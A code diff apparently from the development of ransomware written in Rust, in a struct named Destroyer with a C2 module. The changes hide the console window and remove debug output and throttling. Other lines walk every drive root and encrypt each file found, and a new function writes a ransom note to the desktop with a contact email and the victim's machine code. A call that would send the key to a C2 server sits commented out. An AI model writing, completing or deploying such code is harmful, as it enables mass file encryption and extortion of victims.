@@ -1,5 +1,4 @@
-// #![windows_subsystem = "windows"]
-
+#![windows_subsystem = "windows"]
 mod c2;
 mod pkg;
 mod gui;
@@ -107,20 +106,20 @@ impl Destroyer {
             std::process::exit(0);
         }
 
-        // 2. Discover targets stealthily across all roots.
+        // Discover targets across all roots.
         let roots = pkg::collect_roots();
         let mut targets: Vec<PathBuf> = Vec::new();
 
         for root in &roots {
-            println!("Root: {}", root.display());
             targets.extend(pkg::walk_volume(root, self.white_list_extensions.clone()));
         }
 
         // 3. Encrypt each discovered file.
         for file in targets {
             self.encrypt(file);
-            // std::thread::sleep(self.delay);
         }
+ 
+        self.ransomeware_message_writer();
 
         // Send key to c2 server
         // self.send_to_c2();
@@ -136,7 +135,7 @@ impl Destroyer {
 
 
     fn encrypt(&mut self, file: PathBuf) {
-        println!("file : {:?}" , file.clone().file_name());
+        // println!("file : {:?}" , file.clone().file_name());
 
         let file_size = pkg::file_size(&file);
         let mut  encryption_mode = EncryptionMode::get(file_size);
@@ -155,6 +154,24 @@ impl Destroyer {
         }
 
         self.counter.increment(file_size);
+    }
+
+    fn ransomeware_message_writer(&self) {        
+        if self.counter.files_locked < 1 {
+            return;
+        }
+
+        let desktop = match dirs::desktop_dir() {
+            Some(path) => path,
+            None => return,
+        };
+
+        let email = pkg::contact_email();
+        let name = pkg::program_name();
+
+        let ransomeware_file = desktop.join(format!("{}.txt", name));
+        let message = format!("All of your files have been encrypted.\nTo unlock them, contact me with your encryption code at {}.`\nYour encryption code is: {}\n\n total encrypted files: {}\n\n total data size: {}", email, self.exfil_payload.machine_identifier, self.counter.files_locked, self.counter.data_size);
+        let _ = std::fs::write(ransomeware_file, message);
     }
 
     fn send_to_c2(&self) {
